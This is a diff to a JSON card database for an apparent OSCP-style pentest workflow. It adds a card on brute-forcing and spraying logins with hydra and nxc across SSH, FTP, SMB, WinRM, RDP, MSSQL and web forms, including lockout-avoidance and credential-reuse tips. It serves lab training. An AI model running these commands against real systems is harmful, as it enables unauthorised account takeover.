@@ -1092,7 +1092,117 @@
     "url": "https://github.com/AV10V/OSCP"
    }
   ],
-  "priority": 1
+  "priority": 1,
+  "seeAlso": [
+   {
+    "id": "v6-exp-userspray",
+    "label": "have usernames but no password? brute force the open logins"
+   }
+  ],
+  "ports": null
+ },
+ {
+  "id": "v6-exp-userspray",
+  "phase": "Standalone: Service Exploitation",
+  "title": "Usernames but no password - brute force every open login (SSH, FTP, SMB, RDP, WinRM, web)",
+  "priority": 2,
+  "env": "kali",
+  "kind": "check",
+  "objective": "Turn a list of usernames (from SMB/RPC/LDAP enum, a web page, mail, or Loot) into a working credential by trying them against every login service that is open on this box.",
+  "description": "Names with no password are a lead, not a dead end. Put them in users.txt and run them against every open login in turn: username-as-password and a short list first, rockyou on SSH last. One service at a time, low threads, stop on first hit. On Windows check lockout policy before anything bigger than a handful of guesses.",
+  "workflow": true,
+  "commands": [
+   {
+    "cmd": "printf '%s\\n' admin administrator root '<USER>' > users.txt && cat users.txt",
+    "explanation": "Build the list from what enumeration gave you (rpcclient enumdomusers, SMB share names, web authors, mail addresses, Loot users). Add admin/root for Linux boxes"
+   },
+   {
+    "cmd": "nxc ssh $IP -u users.txt -p users.txt --no-bruteforce --continue-on-success",
+    "explanation": "Username-as-password on SSH, user1:user1 pairs only. Swap ssh for smb, winrm, rdp, ftp, mssql - whatever ports are open. Cheap, and the most common lab win"
+   },
+   {
+    "cmd": "hydra -L users.txt -P /usr/share/seclists/Passwords/Common-Credentials/10k-most-common.txt -e nsr -t 4 -f ssh://$IP",
+    "explanation": "SSH with a short list. -e nsr adds blank, username and reversed username; -f stops at the first hit; -t 4 because SSH throttles and more threads just gives false negatives"
+   },
+   {
+    "cmd": "nxc smb $IP -u users.txt -p /usr/share/seclists/Passwords/Common-Credentials/2023-200_most_used_passwords.txt --continue-on-success",
+    "explanation": "Windows: spray a short list over SMB (works on 445 and tells you admin with Pwn3d!). Check lockout threshold first - nxc smb $IP --pass-pol - and stay under it"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "hydra -L users.txt -P /usr/share/wordlists/rockyou.txt -t 4 -f ssh://$IP",
+    "explanation": "Full rockyou on SSH, only when the short list failed and you have one or two real usernames. Leave it running in a second terminal while you work the other services"
+   },
+   {
+    "cmd": "hydra -L users.txt -P /usr/share/seclists/Passwords/Common-Credentials/10k-most-common.txt -e nsr -f ftp://$IP",
+    "explanation": "FTP (21) with the same list. FTP has no throttle, so hydra's default threads are fine"
+   },
+   {
+    "cmd": "nxc winrm $IP -u users.txt -p /usr/share/seclists/Passwords/Common-Credentials/2023-200_most_used_passwords.txt --continue-on-success",
+    "explanation": "WinRM (5985): a hit here is a shell straight away with evil-winrm. Same lockout rule as SMB"
+   },
+   {
+    "cmd": "nxc rdp $IP -u users.txt -p /usr/share/seclists/Passwords/Common-Credentials/2023-200_most_used_passwords.txt --continue-on-success",
+    "explanation": "RDP (3389). Faster than hydra rdp and reports which users can log on interactively"
+   },
+   {
+    "cmd": "nxc mssql $IP -u users.txt -p users.txt --no-bruteforce --continue-on-success --local-auth",
+    "explanation": "MSSQL (1433) local SQL logins, username-as-password. Also try sa with a blank password"
+   },
+   {
+    "cmd": "hydra -L users.txt -P /usr/share/seclists/Passwords/Common-Credentials/10k-most-common.txt $IP http-post-form '/login:username=^USER^&password=^PASS^:F=Invalid' -t 10 -f",
+    "explanation": "Web login form. Copy the path, field names and the failure string from a real failed login in Burp - the template values here will not match your target"
+   },
+   {
+    "cmd": "hydra -L users.txt -P /usr/share/seclists/Passwords/Common-Credentials/10k-most-common.txt -f $IP http-get /protected/",
+    "explanation": "HTTP Basic auth (a 401 with WWW-Authenticate). Use the real protected path"
+   }
+  ],
+  "expected": "A line like [22][ssh] host: $IP login: USER password: PASS from hydra, or a [+] (Pwn3d!) line from nxc. Everything else is a miss - no output is normal.",
+  "interpretation": "Order is cheap-to-expensive: username-as-password, then a 200-line list, then rockyou on SSH only. Every hit goes into Loot with the service it worked on, then straight into the credential-reuse pass - the same password on SMB, WinRM, RDP and the web app, because lab passwords are reused. On Windows, three bad guesses per user inside the lockout window can lock the account you needed; read --pass-pol first and, if there is a threshold, spray one password across all users rather than many passwords at one user. SSH that answers slowly or drops the connection is throttling - lower -t, do not raise it. A web form that never says Invalid for a correct password needs the S= success string instead of F=.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "A username:password pair logs in to any service. Record it in Evidence and Loot (with the service), then reuse it on every other open login before doing anything else.",
+    "next": "v3-shell-3"
+   },
+   {
+    "set": "done_none",
+    "when": "Username-as-password and the short lists failed on every open login, and a rockyou SSH run ended with no hit - COMPLETE, the way in is not a guessed password."
+   },
+   {
+    "set": "review",
+    "when": "A rockyou run is still going in another terminal, or a web form needs its failure string worked out - leave it running and come back."
+   },
+   {
+    "set": "blocked",
+    "when": "You have no usernames yet - go back to SMB/RPC/LDAP, web and mail enumeration and come back with names."
+   }
+  ],
+  "seeAlso": [
+   {
+    "id": "v6-exp-intro",
+    "label": "the three questions this card answers one of"
+   },
+   {
+    "id": "v3-pwd-4",
+    "label": "hydra & medusa reference"
+   },
+   {
+    "id": "v6-exp-ssh",
+    "label": "SSH: keys and default pairs"
+   },
+   {
+    "id": "v3-sa-24",
+    "label": "web default creds & login brute force"
+   }
+  ],
+  "tools": [
+   "hydra",
+   "nxc"
+  ],
+  "ports": null
  },
  {
   "id": "v3-enum-nxcplus",
